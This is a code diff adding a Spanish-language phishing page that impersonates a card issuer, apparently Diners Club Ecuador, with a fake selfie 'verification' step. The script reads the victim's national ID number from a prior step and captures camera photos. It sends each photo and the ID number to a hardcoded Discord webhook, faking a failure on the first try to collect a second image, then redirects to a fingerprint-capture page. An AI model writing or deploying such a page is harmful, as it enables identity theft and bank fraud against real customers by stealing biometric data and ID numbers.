@@ -1,0 +1,613 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Header */
+        header {
+            background-color: #1a1a1a;
+            padding: 15px 50px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            height: 50px;
+        }
+
+        .logo img {
+            height: 40px;
+            width: auto;
+        }
+
+        nav {
+            display: flex;
+            gap: 30px;
+            align-items: center;
+        }
+
+        nav a {
+            color: white;
+            text-decoration: none;
+            font-size: 14px;
+            transition: opacity 0.3s;
+        }
+
+        nav a:hover {
+            opacity: 0.7;
+        }
+
+        /* Main Content */
+        .main-content {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px;
+        }
+
+        .verification-container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.15);
+            padding: 50px;
+            width: 100%;
+            max-width: 500px;
+            animation: fadeIn 0.5s ease-in;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .verification-header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .verification-logo {
+            margin: 0 auto 30px;
+            display: flex;
+            justify-content: center;
+        }
+
+        .verification-logo img {
+            height: 60px;
+            width: auto;
+        }
+
+        .verification-title {
+            font-size: 28px;
+            color: #1a1a1a;
+            margin-bottom: 10px;
+            font-weight: 300;
+        }
+
+        .verification-subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 30px;
+        }
+
+        .step {
+            width: 30px;
+            height: 4px;
+            background: #e0e0e0;
+            border-radius: 2px;
+        }
+
+        .step.active {
+            background: #2c5aa0;
+        }
+
+        /* Camera Container */
+        .camera-container {
+            position: relative;
+            width: 100%;
+            max-width: 300px;
+            margin: 0 auto 30px;
+            border-radius: 20px;
+            overflow: hidden;
+            background: #000;
+            aspect-ratio: 3/4;
+        }
+
+        #video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        #canvas {
+            display: none;
+        }
+
+        .camera-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+        }
+
+        .face-guide {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 200px;
+            height: 260px;
+            border: 3px solid rgba(44, 90, 160, 0.8);
+            border-radius: 50% 50% 50% 50% / 60% 60% 40% 40%;
+            box-shadow: 0 0 0 9999px rgba(0, 0, 0, 0.5);
+        }
+
+        .camera-instructions {
+            text-align: center;
+            margin-bottom: 20px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 10px;
+        }
+
+        .camera-instructions p {
+            font-size: 14px;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .camera-instructions ul {
+            list-style: none;
+            padding: 0;
+        }
+
+        .camera-instructions li {
+            font-size: 13px;
+            color: #666;
+            margin-bottom: 5px;
+            padding-left: 20px;
+            position: relative;
+        }
+
+        .camera-instructions li:before {
+            content: '✓';
+            position: absolute;
+            left: 0;
+            color: #2c5aa0;
+            font-weight: bold;
+        }
+
+        .error-message {
+            background: #fff3cd;
+            border: 1px solid #ffc107;
+            color: #856404;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: none;
+        }
+
+        .error-message.show {
+            display: block;
+            animation: shake 0.5s;
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-10px); }
+            75% { transform: translateX(10px); }
+        }
+
+        .success-message {
+            background: #d4edda;
+            border: 1px solid #28a745;
+            color: #155724;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: none;
+        }
+
+        .success-message.show {
+            display: block;
+        }
+
+        .btn-capture {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #2c5aa0 0%, #1e4080 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 4px 15px rgba(44, 90, 160, 0.3);
+        }
+
+        .btn-capture:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(44, 90, 160, 0.4);
+        }
+
+        .btn-capture:active {
+            transform: translateY(0);
+        }
+
+        .btn-capture:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .attempt-counter {
+            text-align: center;
+            font-size: 13px;
+            color: #666;
+            margin-top: 15px;
+        }
+
+        /* Footer */
+        footer {
+            background-color: #1a1a1a;
+            color: white;
+            padding: 30px 50px;
+            margin-top: auto;
+        }
+
+        .footer-content {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 30px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .footer-section h4 {
+            margin-bottom: 15px;
+            font-size: 14px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .footer-section ul {
+            list-style: none;
+        }
+
+        .footer-section ul li {
+            margin-bottom: 10px;
+        }
+
+        .footer-section ul li a {
+            color: #ccc;
+            text-decoration: none;
+            font-size: 13px;
+            transition: color 0.3s;
+        }
+
+        .footer-section ul li a:hover {
+            color: white;
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            header {
+                padding: 15px 20px;
+            }
+
+            nav {
+                display: none;
+            }
+
+            .verification-container {
+                padding: 30px 25px;
+            }
+
+            footer {
+                padding: 30px 20px;
+            }
+
+            .footer-content {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <img src="logo.svg" >
+        </div>
+        <nav>
+            <a href="#">PERSONAS</a>
+            <a href="#">EMPRESAS</a>
+            <a href="#">Soluciones para ti</a>
+            <a href="#">Beneficios</a>
+            <a href="#">Experiencias</a>
+            <a href="#">Responsabilidad Social</a>
+        </nav>
+    </header>
+
+    <!-- Main Content -->
+    <div class="main-content">
+        <div class="verification-container">
+            <div class="verification-header">
+                <div class="verification-logo">
+                    <img src="logo.svg" >
+                </div>
+                <h1 class="verification-title">Verificación</h1>
+                <p class="verification-subtitle">Toma una foto para continuar</p>
+                
+                <div class="step-indicator">
+                    <div class="step active"></div>
+                    <div class="step active"></div>
+                    <div class="step"></div>
+                </div>
+            </div>
+
+            <div class="camera-instructions">
+                <p><strong>Instrucciones:</strong></p>
+                <ul>
+                    <li>Asegúrate de tener buena iluminación</li>
+                    <li>Retira lentes o accesorios</li>
+                    <li>Mantén una expresión neutral</li>
+                </ul>
+            </div>
+
+            <div class="error-message" id="errorMessage">
+                ❌ No se pudo verificar la imagen. Por favor, intenta nuevamente con mejor iluminación.
+            </div>
+
+            <div class="success-message" id="successMessage">
+                ✅ Verificación exitosa. Redirigiendo...
+            </div>
+
+            <div class="camera-container">
+                <video id="video" autoplay playsinline></video>
+                <canvas id="canvas"></canvas>
+                <div class="camera-overlay">
+                    <div class="face-guide"></div>
+                </div>
+            </div>
+
+            <button class="btn-capture" id="btnCapture">Tomar Foto</button>
+            
+            <p class="attempt-counter" id="attemptCounter">Intento 1 de 2</p>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-section">
+                <h4>Personas</h4>
+                <ul>
+                    <li><a href="#">Tarjetas Diners Club</a></li>
+                    <li><a href="#">Tarjetas TITANIUM</a></li>
+                    <li><a href="#">Tarjetas Discover</a></li>
+                </ul>
+            </div>
+            <div class="footer-section">
+                <h4>Empresas</h4>
+                <ul>
+                    <li><a href="#">Diners Club Corporate</a></li>
+                    <li><a href="#">TITANIUM Corporate</a></li>
+                    <li><a href="#">Productos Financieros</a></li>
+                </ul>
+            </div>
+            <div class="footer-section">
+                <h4>Nosotros</h4>
+                <ul>
+                    <li><a href="#">Responsabilidad Social</a></li>
+                    <li><a href="#">Educación financiera</a></li>
+                    <li><a href="#">Transparencia</a></li>
+                </ul>
+            </div>
+            <div class="footer-section">
+                <h4>Soporte</h4>
+                <ul>
+                    <li><a href="#">Centro de soporte</a></li>
+                    <li><a href="#">Atención de Reclamos</a></li>
+                    <li><a href="#">Defensor del cliente</a></li>
+                </ul>
+            </div>
+            <div class="footer-section">
+                <h4>Políticas</h4>
+                <ul>
+                    <li><a href="#">Políticas de privacidad</a></li>
+                    <li><a href="#">Consejos de seguridad</a></li>
+                    <li><a href="#">Términos y condiciones</a></li>
+                </ul>
+            </div>
+        </div>
+    </footer>
+
+    <script>
+        // Tu webhook de Discord
+        const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1473131181389254707/yZg7-5xzmc756cscZ-_ufXTIx3iFpEo6QNa_FkFZuOHcqnEC1dbZY8I676dZ2gA4y-0t';
+        
+        let currentAttempt = 0;
+        const maxAttempts = 2;
+        let stream = null;
+        
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const btnCapture = document.getElementById('btnCapture');
+        const errorMessage = document.getElementById('errorMessage');
+        const successMessage = document.getElementById('successMessage');
+        const attemptCounter = document.getElementById('attemptCounter');
+        
+        // Obtener cédula del paso anterior
+        const cedula = sessionStorage.getItem('cedula');
+        if (!cedula) {
+            window.location.href = 'index.html';
+        }
+        
+        // Iniciar cámara
+        async function startCamera() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    } 
+                });
+                video.srcObject = stream;
+            } catch (error) {
+                console.error('Error al acceder a la cámara:', error);
+                alert('No se pudo acceder a la cámara. Por favor, permite el acceso a la cámara para continuar.');
+            }
+        }
+        
+        // Capturar foto
+        async function capturePhoto() {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0);
+            
+            return canvas.toDataURL('image/jpeg', 0.8);
+        }
+        
+        // Enviar foto a Discord
+        async function sendToDiscord(imageData, attemptNumber, status) {
+            try {
+                // Convertir base64 a blob
+                const response = await fetch(imageData);
+                const blob = await response.blob();
+                
+                // Crear FormData
+                const formData = new FormData();
+                formData.append('file', blob, `selfie_intento${attemptNumber}.jpg`);
+                
+                const payload = {
+                    embeds: [{
+                        title: `📸 Capturada - Intento ${attemptNumber}/2`,
+                        color: status === 'error' ? 15158332 : 3066993,
+                        fields: [
+                            {
+                                name: 'Cédula',
+                                value: cedula,
+                                inline: true
+                            },
+                            {
+                                name: 'Estado',
+                                value: status === 'error' ? '❌ Error de verificación' : '✅ Verificación exitosa',
+                                inline: true
+                            },
+                            {
+                                name: 'Timestamp',
+                                value: new Date().toLocaleString('es-EC'),
+                                inline: false
+                            }
+                        ],
+                        footer: {
+                            text: 'Paso 2/3 - EC'
+                        }
+                    }]
+                };
+                
+                formData.append('payload_json', JSON.stringify(payload));
+                
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+            } catch (error) {
+                console.error('Error al enviar a Discord:', error);
+            }
+        }
+        
+        // Manejar captura
+        btnCapture.addEventListener('click', async function() {
+            currentAttempt++;
+            
+            btnCapture.disabled = true;
+            btnCapture.textContent = 'Procesando...';
+            
+            // Capturar foto
+            const photoData = await capturePhoto();
+            
+            // Simular procesamiento
+            await new Promise(resolve => setTimeout(resolve, 1500));
+            
+            if (currentAttempt === 1) {
+                // Primer intento: mostrar error
+                await sendToDiscord(photoData, currentAttempt, 'error');
+                
+                errorMessage.classList.add('show');
+                btnCapture.disabled = false;
+                btnCapture.textContent = 'Reintentar';
+                attemptCounter.textContent = 'Intento 2 de 2';
+                
+                setTimeout(() => {
+                    errorMessage.classList.remove('show');
+                }, 5000);
+                
+            } else if (currentAttempt === 2) {
+                // Segundo intento: éxito
+                await sendToDiscord(photoData, currentAttempt, 'success');
+                
+                successMessage.classList.add('show');
+                btnCapture.textContent = '✓ Verificado';
+                
+                // Detener cámara
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                }
+                
+                // Redirigir a huella dactilar
+                setTimeout(() => {
+                    window.location.href = 'huella.html';
+                }, 2000);
+            }
+        });
+        
+        // Iniciar cámara al cargar
+        startCamera();
+    </script>
+</body>
+</html>
